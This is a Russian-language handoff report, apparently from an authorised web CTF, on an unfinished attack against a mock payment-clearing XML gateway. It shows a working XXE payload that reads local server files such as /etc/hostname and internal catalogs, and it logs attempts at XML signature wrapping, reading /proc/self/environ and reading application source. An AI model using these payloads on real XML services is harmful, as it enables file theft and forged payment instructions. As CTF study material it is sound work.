@@ -1,0 +1,168 @@
+# Meridian Clearing Network — передача материалов CTF другому исследователю / GPT
+
+**Дата исследования:** 4 декабря 2026 г.  
+**Категория:** Web CTF (доступ предоставлен организаторами).  
+**Цель:** `http://89.108.127.99:8097`  
+**Формат флага:** `CTF365{...}`  
+**Статус:** **флаг НЕ получен**, удалённая цепочка `reconcile → commit → receipt` ещё не прошла.
+
+## 1. Условия и способ работы
+
+Участник запускает готовые Python-скрипты локально на Windows командой `py script.py 89.108.127.99 8097`, затем присылает ZIP с HTTP-трассировкой. В среде помощника прямое подключение к IP было недоступно (`Connection refused`); выводы ниже основаны на архивах, полученных с ПК участника. Исходного кода организаторы **не предоставили**.
+
+Для всех ответов в исходных дампах есть `trace.json`; скрипты сохраняют также XML-полезные нагрузки. В раннем широком сканировании встречался HTTP `429 Too Many Requests`, поэтому дальнейшие скрипты делали ограниченное число запросов с паузами.
+
+## 2. Сервис, данные и маршруты — установлено из реальных ответов
+
+- `GET /api/status` → HTTP 200: `Meridian Settlement Gateway`, build `3.1.7`, production; поддержка `MCL-XML/3.1` и `MCL-XML/2.4`.
+- `GET /api/batches` → HTTP 200: пакет `CLR-2610-071`, `1,248,530.00 PLN`, контрагент Baltic Clearing House, статус `Awaiting reconciliation`. Также представлены `CLR-2610-068`, `CLR-2610-062`, `CLR-2610-058` (settled).
+- `GET /api/documents/CLR-2610-071.xml` → подписанный XML-пример.
+- `GET /api/documents/compatibility/manifest.json` → ссылки на три документа совместимости.
+- `GET /api/documents/compatibility/resolver-2026-10.log` → диагностика XML-резолвера.
+- `GET /api/documents/compatibility/clearing-dtd.diff` → изменения DTD.
+- `GET /api/documents/compatibility/route-review.txt` → логика миграции.
+- `GET /api/documents/clearing-migration-note.txt` → профиль миграции `MCL-31`.
+- `POST /api/imports/preview` (`Content-Type: application/xml`) → предварительный разбор XML; **не проверяет окончательно подпись** (`signature_state: "Pending validation"`).
+- `POST /api/imports/reconcile` (`Content-Type: application/xml`) → сверка подписи/авторизации; практически все допустимые XML получали HTTP 422.
+- `POST /api/imports/commit` + заголовок `X-Meridian-Reconciliation: <token>` → подтверждение; без действительного токена HTTP 422 `Reconciliation proof expired or invalid`.
+- `GET /api/receipts/<receipt_id>` — маршрут, который скрипты предусмотрели после успешного `commit`; успешное получение квитанции **на целевом сервере не подтверждено**.
+
+Оригинальный XML:
+- корень `m:ClearingEnvelope`, пространство имён `urn:meridian:clearing:2024`, `Version="3.1"`;
+- `DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd"`;
+- `ds:Signature` находится в `m:Header`;
+- `ds:Reference URI="#INST-071-A"`, SHA-256, эксклюзивная каноникализация XML;
+- подписанная `m:Instruction Id="INST-071-A"`: `Batch=CLR-2610-071`, `Account=OPS-DAILY-01`, `Operation=reconcile`, `Amount=0.00`, `Currency=PLN`;
+- `m:Narrative` содержит `&footer;`.
+
+**Нюанс:** между запросами подпись `SignatureValue` исходного XML менялась, хотя подписанная инструкция оставалась прежней. Для дальнейших тестов брать **свежий** XML из `GET /api/documents/CLR-2610-071.xml`; старую подпись из зашитого примера считать ненадёжной. Исходный `DigestValue` в архиве: `yx5cba6hpweVUq2T0JnHBPW8RB7c5B8EoL65fz352AQ=`.
+
+## 3. Подтверждённая уязвимость — XXE, локальное чтение текстовых файлов
+
+При замене `&footer;` в `m:Narrative` на внешнюю сущность, объявленную в DTD, например:
+
+```xml
+<!DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd" [
+  <!ENTITY meridianProbe SYSTEM "file:///etc/hostname">
+]>
+```
+
+и помещении `&meridianProbe;` в `m:Narrative`, сервер `POST /api/imports/preview` ответил HTTP 200 с содержимым файла `/etc/hostname` в поле `narrative`: `d9a4650fc734`.
+
+**Это реально подтверждённое чтение файла через XXE**, а не гипотеза. Оно работает, когда содержимое файла допустимо для включения как XML-текст. Сам `preview` на подобный XML отвечает `signature_state: "Pending validation"`: нельзя делать вывод, что подпись прошла криптографическую проверку.
+
+Из `clearing-dtd.diff` получены объявления:
+
+```dtd
+<!ENTITY footer "Meridian Clearing Network | Reconciliation record | Internal use">
+<!ENTITY ledgerProfile SYSTEM "file:///app/private/ledger-mapping.txt">
+<!ENTITY integrationCatalog SYSTEM "file:///app/private/integration-catalog.xml">
+```
+
+**Реально прочитано через XXE:**
+
+`/app/private/integration-catalog.xml` (вывод в `narrative`):
+
+```text
+MERIDIAN ROUTE DIRECTORY / revision 31
+Lane RECONCILIATION: batch CLR-2610-071; ledger OPS-DAILY-01; operation reconcile
+Lane ARCHIVE: batch CLR-2610-071; ledger ESCROW-AUDIT-71; operation release
+Legacy migration profile: MCL-31
+```
+
+`/app/private/ledger-mapping.txt`:
+
+```text
+MERIDIAN / compatibility mapping register (MCL-31)
+Resolver reads the interchange 2.4 catalog from /app/private/integration-catalog.xml.
+Historic authorizations are retained for audit replay; current posting is stored separately.
+Interchange QA / revision 31
+```
+
+`/app/requirements.txt`:
+
+```text
+flask
+gunicorn
+itsdangerous
+lxml
+cryptography
+```
+
+Ключевой документ `/api/documents/compatibility/route-review.txt`:
+
+```text
+Interchange migration / route review 31
+Before: both signature validation and booking selected the sole Operations/Instruction.
+After: archive replay retains issuer-signed records for documentary continuity.
+The current booking instruction is held separately in the imported operations register.
+Audit replay should compare the signed reference and current posting context.
+QA note: reconciliation and authorization are tracked as distinct milestones.
+```
+
+**Вероятное направление задачи:** рассинхронизация выбора подписанного и исполняемого XML-элемента (XML Signature Wrapping / archive replay); **эксплуатация пока НЕ доказана**. Значения для предполагаемой новой инструкции: `Batch=CLR-2610-071`, `Account=ESCROW-AUDIT-71`, `Operation=release`, `Currency=PLN`. Сумма не установлена как требование операции: пробовали `0.00` и `1248530.00`.
+
+## 4. Что проверяли: хронология и результаты
+
+| Этап | Файлы | Проверки | Результат |
+|---|---|---|---|
+| Разведка | `meridian_recon.py`, `meridian_dump.zip` | Сканирование HTTP-адресов, HTML/JS/документов | Найдены маршруты и XML-пример; часть ответов `429` |
+| XML probe (1) | `meridian_probe.py`, `meridian_probe_dump.zip` | Оригинальный XML; заголовок v2.4; XXE `/etc/hostname`; вторая активная инструкция | `preview`+XXE работает. Вторая инструкция: `422 One active instruction is required`. Оригинал на `reconcile`: `422 Historic authorization reference missing` |
+| XXE (2) | `meridian_xxe_stage2.py`, `meridian_stage2_dump.zip` | Чтение DTD diff, каталогов и локальных файлов | Прочитаны `integration-catalog.xml` и `ledger-mapping.txt`, обнаружен путь `ESCROW-AUDIT-71 / release` |
+| Wrapping (3) | `meridian_stage3.py`, `meridian_stage3_dump.zip` | 21 XML-вариант расположения сохранённой подписанной инструкции и исторических ссылок | Все 21 `reconcile` → `422 Historic authorization reference missing`; `preview` операции `release` работает |
+| Authorization fields (4) | `meridian_stage4.py`, `meridian_stage4_dump.zip` | 17 вариантов вложенных элементов, атрибутов, `HistoricAuthorizationRef` и др. | Все 17 → тот же `422 Historic authorization reference missing` |
+| Source read (5) | `meridian_stage5.py`, `meridian_stage5_dump.zip` | Через XXE попытка получить `app.py`, другие модули, конфиг, `XInclude` | `/app/app.py` даёт `422 StartTag: invalid element name, line 49, column 35 (app.py, line 49)` — файл присутствует, но его текст не выдаётся; `requirements.txt` удалось прочитать. XInclude не помог |
+| HTTP auth/commit (6) | `meridian_stage6.py`, `meridian_stage6_dump.zip` | Варианты HTTP-заголовков для исторической авторизации; `.env`; `/proc/self/environ`; `commit` без токена | Все `reconcile` → прежняя ошибка. `commit` без proof → `422 Reconciliation proof expired or invalid`. `/proc/self/environ` ломает XML из-за `NUL` (`Char 0x0 ...`). `.env` не раскрыт |
+| Session/signature checks (7) | `meridian_stage7.py`, `meridian_stage7_dump.zip` | Cookies после `preview`, изменения `ds:Signature`, попытки HTTP-доступа к исходнику | Сессия не помогла; без подписи `Invalid signature container`; без reference `Unsupported reference count`; с неверной ссылкой `Signature reference is ambiguous`; пустой URI `Invalid reference URI`. Доступ к Python-коду по HTTP: `404` |
+| DTD gadget | `meridian_dtd_probe.py`, `meridian_dtd_dump.zip` | Три варианта Local DTD Repurposing (Yelp / DocBook 4.5 / 4.4) | Все `200` с обычным `preview`; исходник не утёк, техника не сработала |
+| Stage 8 | `meridian_stage8.py`, `meridian_stage8_smoketest.zip` | Предусмотрены OPTIONS-проверки отдельных auth/archive API, другие XML-документы, тесты подписи и 4 варианта archive wrapping | **Только локальный MOCK-тест**. Против удалённого Meridian дампа Stage 8 **нет**, успех на реальном сервисе не подтверждён |
+
+Ошибки сверки — дословно:
+
+```json
+{"detail":"Historic authorization reference missing","error":"Reconciliation refused","ok":false}
+```
+
+Без токена подтверждения:
+
+```json
+{"detail":"Reconciliation proof expired or invalid","error":"Authorization refused","ok":false}
+```
+
+Дополнительная диагностика сигнатуры:
+
+```text
+Invalid signature container
+Unsupported reference count
+Signature reference is ambiguous
+Invalid reference URI
+```
+
+### Важные ограничения и интерпретация
+
+1. `reconcile` отклоняет **даже свежий оригинальный документ сервера** с исторической ошибкой. Она не доказывает, что наш wrapping не подходит — возможно, ещё не создан отдельный объект/референс авторизации.
+2. Судя по `route-review.txt`, «проверка подписи» и «текущее проведение платежа» специально разведены. Но **реальное прохождение криптографической проверки** изменённых документов не подтверждено: до неё могла срабатывать другая ошибка.
+3. Запись `signature_state: Pending validation` из `preview` не означает успешной криптографической валидации.
+4. Попытки читать вероятные файлы с пустым `narrative` не доказывают их отсутствия во всех случаях, только что через данный канал содержимое не получено.
+5. `meridian_stage8_smoketest.zip` содержит `CTF365{LOCAL_TEST_ONLY}` — **заглушка локального сервера, НЕ настоящий флаг**. Не путать с выводом целевого сервера.
+6. Для архива `CLR-2610-071` осталась нерешённой «историческая ссылка авторизации»; именно она блокирует выдачу `reconciliation_token`.
+
+## 5. Что стоит попробовать следующим (гипотезы, НЕ результаты)
+
+**Приоритет 1 — точно установить механизм `Historic authorization reference`.** Найти реальные исторические записи и источник ссылки; установить, должен ли это быть отдельный документ/API/элемент реестра, а не случайный XML-тег. Изучить имена и поля в доступных архивных документах/JavaScript и точные ответы на OPTIONS/GET. Не повторять 38 вариантов элементов Stage 3–4.
+
+**Приоритет 2 — прочитать `app.py` способом, совместимым с XML-парсером.** `/app/app.py` обнаружен через ошибку XML, но включение через обычную сущность не позволяет получить содержимое, поскольку символы кода нарушают XML. Уже опробованы обычное XXE, XInclude и три конкретных DocBook DTD-гаджета — без успеха. Изучать способы, которые действительно поддерживает установленный `lxml`; прежде чем отправлять новый скрипт, проверить формирование и локальную воспроизводимость подхода.
+
+**Приоритет 3 — свежая подпись и архивный replay.** Использовать актуальный документ с сервера и не трогать байты подписанного `<m:Instruction Id="INST-071-A">`; проверить, какую именно часть видит система сверки и откуда берёт *current posting context*. Сама возможность подменить операцию на `release` в `preview` ещё не равна успеху на `reconcile`/`commit`.
+
+**Приоритет 4 — Stage 8 на настоящем сервере:** при необходимости выполнить `py meridian_stage8.py 89.108.127.99 8097` и проанализировать `meridian_stage8_dump.zip`, строго отличая его от mock-теста.
+
+## 6. Что передать новому ChatGPT
+
+Лучше приложить **этот отчёт и архив исходных дампов/скриптов**, чтобы он самостоятельно прочитал `trace.json`, сохранённые payload XML и ошибки. Самые полезные для начала: `meridian_probe_dump.zip`, `meridian_stage2_dump.zip`, `meridian_stage3_dump.zip`, `meridian_stage5_dump.zip`, `meridian_stage7_dump.zip`, плюс `meridian_stage8.py`.
+
+Просьба новому помощнику: **не заявлять об успешном захвате / флаге без реального ответа Meridian**, не повторять старые названия XML-тегов и не считать локальный mock-флаг настоящим. Если прямая сеть недоступна, создать Python-скрипт для Windows (`py`), сохраняющий диагностический ZIP, но выбирать новые проверки по данным старых ответов.
+
+---
+
+**Краткий итог:** XXE доказана. Прочитан внутренний каталог, указывающий на `ESCROW-AUDIT-71 / release`. Публичный подписанный XML позволяет сохранить `INST-071-A` при изменении активной инструкции. Однако `reconcile` на всех испытанных валидных структурных вариантах требует неизвестную `Historic authorization reference`, а `commit` требует токен сверки. Настоящий флаг не найден.
